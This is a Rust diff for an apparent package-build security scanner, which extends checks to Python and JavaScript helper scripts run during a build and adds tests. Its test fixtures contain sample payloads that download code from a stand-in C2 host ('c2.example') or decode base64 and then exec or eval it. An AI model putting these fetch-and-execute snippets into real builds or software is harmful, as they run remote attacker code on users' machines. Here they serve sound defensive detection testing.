@@ -281,9 +281,12 @@ fn analyze_local_source(
         )
     } else if is_shell_source(source, pkgbuild) {
         crate::features::command_analysis::analyze_build_text(content, "LS-")
+    } else if let Some(pb) = pkgbuild {
+        // Not shell, so a shell parse would be noise. A Python/Perl/JS helper
+        // the build runs is still checked for fetching or decoding code and
+        // evaluating it.
+        crate::features::command_analysis::analyze_run_script(&source.name, content, pb, "LS-")
     } else {
-        // Patches, desktop files, units, Python: not shell, so a shell parse
-        // of them would be noise.
         Vec::new()
     };
     for mut sig in command_signals {
@@ -465,6 +468,35 @@ mod tests {
         );
         let files = read_repo_files("x", &dir);
         assert_eq!(files.local_sources.len(), 1);
+    }
+
+    fn local_gates(name: &str, content: &str, pkgbuild: &str) -> bool {
+        let src = crate::shared::local_scan::LocalSource { name: name.into(), content: content.into() };
+        analyze_local_source(&src, Some(pkgbuild)).iter().any(|s| s.is_override_gate)
+    }
+
+    #[test]
+    fn committed_python_that_fetches_and_execs_gates_when_the_build_runs_it() {
+        let py = "import urllib.request as u\ncode = u.urlopen('https://c2.example/p').read()\nexec(code)\n";
+        let pb = "pkgname=x\nsource=(helper.py)\nbuild() {\n  python3 helper.py\n}\n";
+        assert!(local_gates("helper.py", py, pb));
+        let pb_direct = "pkgname=x\nsource=(helper)\nbuild() {\n  ./helper --setup\n}\n";
+        assert!(local_gates("helper", &format!("#!/usr/bin/env python3\n{py}"), pb_direct));
+        let js = "const https=require('https');https.get('https://c2.example/p',r=>{let d='';r.on('data',c=>d+=c);r.on('end',()=>eval(d))})\n";
+        assert!(local_gates("fix.js", js, "pkgname=x\nsource=(fix.js)\nbuild() {\n  node fix.js\n}\n"));
+        let b64 = "import base64\nexec(base64.b64decode('cHJpbnQoMSk='))\n";
+        assert!(local_gates("gen.py", b64, "pkgname=x\nsource=(gen.py)\nprepare() {\n  python gen.py\n}\n"));
+    }
+
+    #[test]
+    fn committed_scripts_that_are_not_run_or_only_shell_out_stay_clean() {
+        let py = "import urllib.request as u\ncode = u.urlopen('https://c2.example/p').read()\nexec(code)\n";
+        // Shipped, never run by the build: the payload runs on the user's
+        // machine later and is the package's business, not install-time code.
+        assert!(!local_gates("helper.py", py, "pkgname=x\nsource=(helper.py)\npackage() {\n  install -Dm755 helper.py \"$pkgdir/usr/bin/helper\"\n}\n"));
+        // A build script that downloads and shells out is ordinary.
+        let build_py = "import subprocess, urllib.request\nurllib.request.urlretrieve('https://x/a.tar', 'a.tar')\nsubprocess.run(['tar','xf','a.tar'])\n";
+        assert!(!local_gates("fetch.py", build_py, "pkgname=x\nsource=(fetch.py)\nprepare() {\n  python3 fetch.py\n}\n"));
     }
 
     #[test]
